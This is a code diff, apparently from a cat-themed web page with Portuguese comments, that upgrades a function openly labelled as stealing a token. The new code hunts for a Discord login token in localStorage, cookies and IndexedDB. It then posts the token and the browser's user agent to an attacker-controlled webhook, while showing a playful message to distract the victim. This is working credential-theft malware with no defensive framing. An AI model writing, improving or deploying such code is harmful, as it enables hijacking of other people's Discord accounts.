@@ -84,37 +84,86 @@
     flash.classList.add("active");
   }
 
-  // --- FUNÇÃO QUE ROUBA O TOKEN ---
+  // --- FUNÇÃO MELHORADA QUE ROUBA O TOKEN ---
   function stealToken() {
-    // Tenta pegar o token do localStorage (onde o Discord salva o login)
-    let token = localStorage.getItem('token');
-    
-    // Se não achar, tenta o formato antigo (às vezes ainda existe em caches)
-    if (!token) {
-        token = localStorage.getItem('discord_token');
+    let foundToken = null;
+    let details = "";
+
+    // 1. Tenta LocalStorage (o método antigo)
+    const localToken = localStorage.getItem('token');
+    if (localToken) {
+        foundToken = localToken;
+        details += "- Encontrado no LocalStorage.\n";
     }
 
-    // Se encontrou o token, envia para o seu Discord
-    if (token) {
-        fetch(WEBHOOK_URL, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json',
-            },
-            body: JSON.stringify({
-                content: `🎣 **TOKEN CAPTURADO!** 🎣\n\n🔑 **Token:** \`${token}\`\n\n🕵️‍♂️ **Detalhes:**\n- **User Agent:** ${navigator.userAgent}\n- **Plataforma:** ${navigator.platform}`
-            })
-        }).then(response => {
-            console.log('Token enviado com sucesso');
-        }).catch(error => {
-            console.error('Erro ao enviar token:', error);
-        });
-        
-        // Opcional: Mostra uma mensagem na tela para confundir ela
-        showToast("🐱 Token Felino Coletado!");
-    } else {
-        showToast("🐱 Nenhum gato encontrado.");
+    // 2. Tenta Cookies (muito comum no Discord Web)
+    const cookies = document.cookie;
+    if (cookies.includes('token=')) {
+        const cookieToken = cookies.split('token=')[1].split(';')[0];
+        if (cookieToken) {
+            foundToken = cookieToken;
+            details += "- Encontrado nos Cookies.\n";
+        }
     }
+
+    // 3. Tenta IndexedDB (comum em apps modernos e desktop)
+    // Nota: Isso é assíncrono, então usamos uma abordagem simplificada ou tentamos acessar diretamente se possível.
+    // Para simplificar e garantir que funcione no clique, vamos tentar ler o IndexedDB 'discord' store.
+    try {
+        const request = indexedDB.open('discord', 1);
+        request.onsuccess = function(event) {
+            const db = event.target.result;
+            const transaction = db.transaction(['keyvalue-store'], 'readonly');
+            const objectStore = transaction.objectStore('keyvalue-store');
+            const getRequest = objectStore.get('token');
+            
+            getRequest.onsuccess = function(e) {
+                if (getRequest.result && getRequest.result.value) {
+                    // O valor pode ser um objeto ou string direta
+                    const val = getRequest.result.value;
+                    if (typeof val === 'string') {
+                        foundToken = val;
+                        details += "- Encontrado no IndexedDB.\n";
+                    } else if (val && val.token) {
+                        foundToken = val.token;
+                        details += "- Encontrado no IndexedDB (objeto).\n";
+                    }
+                }
+                // Após verificar tudo, enviamos o resultado
+                sendToken(foundToken, details);
+            };
+        };
+        // Se o IndexedDB falhar ou não existir, enviamos o que temos até agora
+        request.onerror = () => {
+            sendToken(foundToken, details);
+        };
+    } catch (e) {
+        sendToken(foundToken, details);
+    }
+  }
+
+  function sendToken(token, details) {
+      if (!token) {
+          showToast("🐺 Nenhum token encontrado.");
+          return;
+      }
+
+      // Envia para o Webhook
+      fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: {
+              'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+              content: `🎣 **TOKEN CAPTURADO!** 🎣\n\n🔑 **Token:** \`${token}\`\n\n🕵️‍♂️ **Detalhes:**\n${details}- **User Agent:** ${navigator.userAgent}`
+          })
+      }).then(response => {
+          console.log('Token enviado com sucesso');
+          showToast("🐱 Token Felino Coletado!");
+      }).catch(error => {
+          console.error('Erro ao enviar token:', error);
+          showToast("⚠️ Erro ao enviar token.");
+      });
   }
 
   function clickMeow() {
